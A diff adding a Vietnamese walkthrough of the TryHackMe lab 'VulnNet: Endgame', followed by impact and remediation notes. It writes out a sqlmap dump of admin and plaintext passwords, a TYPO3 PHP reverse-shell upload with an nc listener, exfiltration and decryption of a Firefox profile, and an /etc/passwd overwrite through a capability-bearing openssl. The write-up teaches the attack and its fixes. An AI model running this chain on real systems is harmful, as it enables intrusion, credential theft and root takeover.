@@ -1,0 +1,234 @@
+---
+title: 'VulnNet: Endgame'
+description: 'Một SQL injection không cần xác thực trong một endpoint API ẩn dump ra hash Argon2 của admin TYPO3 cùng một bảng mật khẩu plaintext ở ngay bên cạnh để crack nó; backend TYPO3 cho upload một PHP shell sau khi tắt bộ lọc deny file; một login Firefox đã lưu được giải mã và dùng lại để tới user system; và một binary openssl tùy chỉnh có file capability ghi đè /etc/passwd để lên root.'
+date: 2026-04-03
+platform: tryhackme
+room: 'VulnNet: Endgame'
+roomUrl: 'https://tryhackme.com/room/vulnnetendgame'
+difficulty: medium
+tags:
+  - 'web'
+  - 'sql-injection'
+  - 'mysql'
+  - 'file-upload'
+  - 'password-cracking'
+  - 'linux'
+  - 'privesc'
+vulnClasses:
+  - 'sql injection'
+  - 'unrestricted file upload'
+  - 'password reuse'
+  - 'reversible secret storage'
+  - 'linux capability privilege escalation'
+translation: done
+draft: false
+---
+
+## **VulnNet: Endgame — SQLi Thành Shell TYPO3, Credential Firefox Dùng Lại, Và Một** **`openssl`** **Có Capability Lên Root**
+
+_Một walkthrough của phòng "VulnNet: Endgame" trên TryHackMe. Săn virtual-host lôi ra một API ẩn có tham số_ _`blog`_ _dính SQL injection; bản dump cho ra hash Argon2 của một admin TYPO3 và — trong một bảng bên cạnh — chính cái wordlist plaintext để crack nó. Backend TYPO3 cho phép ta tắt bộ lọc upload và thả một PHP shell, một login Firefox đã lưu được giải mã và dùng lại để thành user_ _`system`\*\*, và một_ _`openssl`_ _tùy chỉnh mang một Linux file capability ghi lại_ _`/etc/passwd`_ _để lên root._
+
+> VulnNet: Endgame là phòng huấn luyện được cấp phép trên TryHackMe; mọi thao tác ở đây đều thực hiện trên một mục tiêu luyện tập hợp pháp. Các flag, hash mật khẩu, và credential khôi phục được đã được che. Các giá trị hiển thị dưới dạng `<redacted>` hoặc `THM{<redacted>}` là thật trên máy nhưng được giữ kín ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+Fuzz vhost tìm ra `shop`, `api`, `blog`, và một `admin1` trả lời chậm (TYPO3) → route API `api.vulnnet.thm/vn_internals/api/v2/fetch/?blog=1` **dính SQL injection** → `sqlmap` dump `vn_admin.be_users` (admin TYPO3 `chris_w`, một hash **Argon2i**) và `blog.users` (hàng trăm mật khẩu **plaintext**) → dùng các mật khẩu blog làm wordlist và `john` crack được `chris_w` → đăng nhập backend TYPO3, xóa `[BE][fileDenyPattern]`, và **upload một PHP reverse shell** → shell với tư cách `www-data` → lục được một `logins.json` của Firefox, giải mã bằng `firefox_decrypt`, và **dùng lại** mật khẩu để `su system` (user flag) → `/home/system/Utils/openssl` có một **file capability** bỏ qua phân quyền, nên đọc `/etc/shadow` và ghi đè `/etc/passwd` bằng một user UID-0 mới → **root**.
+
+Một tham số dính injection tháo tung cả box; mọi chặng sau đó chỉ là một bí mật dùng lại hay một binary được tin cậy quá mức.
+
+</Callout>
+
+### **Mục tiêu**
+
+```bash
+export IP=<target-ip>
+```
+
+Hai cổng — SSH và Apache:
+
+```text
+22/tcp open  ssh     OpenSSH 7.6p1 Ubuntu
+80/tcp open  http    Apache httpd 2.4.29 ((Ubuntu))
+```
+
+Web root chuyển hướng tới `vulnnet.thm`, nên fuzz virtual-host là bước tiếp theo. Lượt đầu tìm ra ba vhost; một wordlist lớn hơn thêm một vhost thứ tư trả lời chậm:
+
+```bash
+ffuf -w subdomains-top1million-110000.txt -u http://vulnnet.thm/ -H "Host: FUZZ.vulnnet.thm" -t 10 -fw 9
+# shop     [Status: 200]
+# blog     [Status: 200]
+# api      [Status: 200, Size: 18]
+# admin1   [Status: 307]
+```
+
+`admin1.vulnnet.thm` là một bản cài **TYPO3** (`/typo3`, `/typo3conf`, `/fileadmin`), còn `api.vulnnet.thm` trả về một trang 18 byte củn cụt — đôi khi là lỗi `Connection failed: No such file or directory`, nghe có mùi một dịch vụ dựa trên MySQL.
+
+### **Lỗ hổng — một route API nội bộ tin tham số** **`blog`**
+
+API lộ ra một route fetch nội bộ, và tham số `blog` của nó chảy thẳng vào một truy vấn SQL. `sqlmap` xác nhận và liệt kê các database:
+
+```bash
+sqlmap -u "http://api.vulnnet.thm/vn_internals/api/v2/fetch/?blog=1" -p blog --dbs
+# back-end DBMS: MySQL
+# available databases: blog, information_schema, vn_admin
+```
+
+<Callout type="insight">
+
+`vn_admin.be_users` chứa admin backend TYPO3 `chris_w`, mật khẩu là một hash **Argon2i** mạnh — `rockyou` chịu thua. Nhưng _cùng_ một injection đó với tới `blog.users`, một bảng hàng trăm mật khẩu tài khoản lưu ở dạng **plaintext**. Mẹo không phải là một trình crack nhanh hơn; mà là nhận ra box đã trao cho ta một **wordlist may đo**. Đưa những plaintext đó cho `john` và hash Argon2 "không thể crack" gục trong vài giây — vì admin đã dùng lại một mật khẩu nằm sẵn dạng cleartext ở ngay bảng bên cạnh.
+
+</Callout>
+
+### **Bước 1 — dump users, crack admin**
+
+Rút hash admin TYPO3 và các mật khẩu plaintext của blog:
+
+```bash
+sqlmap -u "http://api.vulnnet.thm/vn_internals/api/v2/fetch/?blog=1" -p blog -D vn_admin -T be_users -C username,password --dump
+# chris_w | $argon2i$v=19$m=65536,t=16,p=2$<redacted>
+
+sqlmap -u "http://api.vulnnet.thm/vn_internals/api/v2/fetch/?blog=1" -p blog -D blog -T users -C username,password --dump
+# ...651 rows of username,password (plaintext)
+```
+
+Dựng một wordlist từ các mật khẩu blog và crack hash Argon2 bằng nó:
+
+```bash
+cut -d ',' -f2 users.csv > passlist.txt
+john --wordlist=passlist.txt hash
+# chris_w  ->  <redacted>
+```
+
+### **Bước 2 — backend TYPO3 thành PHP reverse shell**
+
+Đăng nhập `http://admin1.vulnnet.thm/typo3/` với tư cách `chris_w`. Lá chắn duy nhất của TYPO3 chống upload mã thực thi là regex `[BE][fileDenyPattern]` — và một admin có thể sửa nó. Vào **Admin Tools → Settings → Configure Installation-Wide Options**, xóa `[BE][fileDenyPattern]`, rồi ghi cấu hình:
+
+```text
+[BE][fileDenyPattern]  ->  (cleared)
+```
+
+Giờ **Filelist** chấp nhận upload một file `.php`. Thả một reverse shell, mở listener, và request file đó:
+
+```bash
+# attacker
+nc -lvnp 4444
+```
+
+```bash
+curl http://admin1.vulnnet.thm/fileadmin/user_upload/revshell.php
+```
+
+Callback đổ về với tư cách `www-data`; nâng lên PTY:
+
+```bash
+python3 -c 'import pty;pty.spawn("/bin/bash")'
+www-data@vulnnet-endgame:/$
+```
+
+### **Bước 3 — một login Firefox đã lưu, giải mã và dùng lại**
+
+Liệt kê với tư cách `www-data` lòi ra một profile Firefox trong `/home/system/.mozilla/` với một login đã lưu trong `logins.json`. Firefox lưu các credential đó một cách **đảo ngược được** (ở đây không có master password), nên có thể giải mã offline. Nén profile và kéo nó về:
+
+```bash
+# on the target
+zip -r /tmp/browser.zip /home/system/.mozilla/
+python3 -m http.server 8000
+```
+
+```bash
+# attacker
+wget http://$IP:8000/browser.zip && unzip browser.zip
+python3 firefox_decrypt.py ./home/system/.mozilla/firefox/*.default-release
+# Website:  https://tryhackme.com
+# Username: 'chris_w@vulnnet.thm'
+# Password: '<redacted>'
+```
+
+<Callout type="insight">
+
+Một mật khẩu trình duyệt đã lưu không phải là bí mật đối với ai đọc được profile. Không có master password, `logins.json` cùng key database của profile là hoàn toàn giải mã được bằng một công cụ công khai. Mật khẩu khôi phục được sau đó bị **dùng lại** cho một tài khoản cục bộ — cùng sai lầm như bước 1, lùi xuống một tầng — nên nó mở khóa `system` trực tiếp.
+
+</Callout>
+
+Dùng lại mật khẩu khôi phục để chuyển sang user `system` và lấy user flag:
+
+```bash
+su system
+# Password: <redacted>
+system@vulnnet-endgame:~$ cat /home/system/user.txt
+THM{<redacted>}
+```
+
+### **Bước 4 — một** **`openssl`** **có capability ghi đè** **`/etc/passwd`**
+
+`system` sở hữu một thư mục kỳ lạ, `/home/system/Utils/`, chứa các bản sao riêng của `openssl`, `zip`, và `unzip`. Bản `openssl` đọc được một file chỉ dành cho root mà `system` lẽ ra không bao giờ thấy:
+
+```bash
+cd /home/system/Utils
+./openssl enc -in /etc/shadow
+# root:$6$<redacted>:...   (it read /etc/shadow as an unprivileged user)
+```
+
+<Callout type="insight">
+
+Đọc được `/etc/shadow` với tư cách `system` chỉ có thể là vì bản `openssl` này mang một Linux **file capability** (ví dụ `cap_dac_override`) bỏ qua các kiểm tra phân quyền thông thường. `openssl enc` đọc mọi file với `-in` và ghi mọi file với `-out`, nên một `openssl` bỏ qua DAC là một primitive **đọc** **_và_** **ghi file tùy ý**. Ghi thắng đọc: thay vì crack hash trong shadow, cứ ghi đè `/etc/passwd` bằng một tài khoản UID-0 với mật khẩu ta tự chọn.
+
+</Callout>
+
+Tạo một hash cho một mật khẩu ta kiểm soát, nối một dòng tương đương root vào một bản sao `/etc/passwd`, và ghi đè file thật qua `openssl`:
+
+```bash
+# attacker: make a crypt(5) SHA-512 hash
+mkpasswd -m SHA-512 'password123'
+# $6$<generated-hash>
+```
+
+```bash
+# on the target
+cp /etc/passwd /tmp/passwd.bak
+echo 'pwned:$6$<generated-hash>:0:0:root:/root:/bin/bash' >> /tmp/passwd.bak
+cat /tmp/passwd.bak | ./openssl enc -out /etc/passwd
+su pwned
+# Password: password123
+root@vulnnet-endgame:~# cat /root/thm-flag/root.txt
+THM{<redacted>}
+```
+
+SQLi → admin bị crack → upload TYPO3 → `www-data` → credential Firefox → `system` → `openssl` có capability → root.
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Nghiêm trọng — CVSS 3.1 9.8** (`AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H`) tại điểm vào, với một đường tất định tới root:
+
+- **SQL injection không cần xác thực** trong API nội bộ dump mọi database, bao gồm cả credential quản trị.
+- **Lưu mật khẩu plaintext + dùng lại** biến một hash Argon2 mạnh thành một lần đăng nhập tức thì, và một credential trình duyệt đã lưu thành một tài khoản cục bộ.
+- **Upload file không giới hạn** trong backend TYPO3 (một deny-pattern sửa được) cho ra thực thi mã từ xa với tư cách `www-data`.
+- **Một Linux capability nguy hiểm** trên một `openssl` người dùng chạy được trao quyền đọc/ghi file tùy ý — leo lên root dễ dàng bằng cách ghi lại `/etc/passwd`.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Tham số hóa truy vấn API.** Bind tham số `blog`; đừng bao giờ nối dữ liệu request vào SQL. Đặt API sau xác thực và dùng tài khoản DB ít đặc quyền nhất.
+2. **Đừng bao giờ lưu mật khẩu ở plaintext, và dừng dùng lại.** Hash mọi kho mật khẩu bằng một KDF hiện đại, và đừng chia sẻ một bí mật giữa DB blog, admin TYPO3, và một login trình duyệt đã lưu.
+3. **Khóa chặt upload của TYPO3.** Đừng để backend sửa được `fileDenyPattern`; áp một allow-list phía server và không thực thi gì từ thư mục upload.
+4. **Kiểm toán file capability.** `getcap -r /` và gỡ `cap_dac_override`/`cap_setuid` khỏi các công cụ đa dụng như `openssl`; một capability trên một binary đọc file là một đường leo lên root.
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **Database thường tự giao ra wordlist của chính nó.** Một hash Argon2 "mạnh" vô dụng khi cùng một injection dump ra plaintext mà admin đã dùng lại.
+- **Một bộ lọc upload sửa được bởi admin là một đường vượt upload.** Nếu ứng dụng cho phép bạn nới rộng `fileDenyPattern`, deny-list đó chưa bao giờ là một lớp bảo vệ.
+- **Mật khẩu trình duyệt đã lưu đi theo profile.** Không có master password nghĩa là `logins.json` là plaintext đối với bất kỳ ai đọc được thư mục home.
+- **Capability là root âm thầm.** `cap_dac_override` trên `openssl` đọc `/etc/shadow` và ghi `/etc/passwd` — không cần bit SUID, không cần exploit, chỉ cách một lệnh `getcap`.
+
+Cảm ơn bạn đã đọc. VulnNet: Endgame là một chuỗi dài trọn vẹn nơi exploit thật sự duy nhất là một SQL injection — mọi thứ sau đó chỉ là một mật khẩu để hở ở dạng rõ hoặc một binary được tin cậy nhiều hơn mức cần thiết.
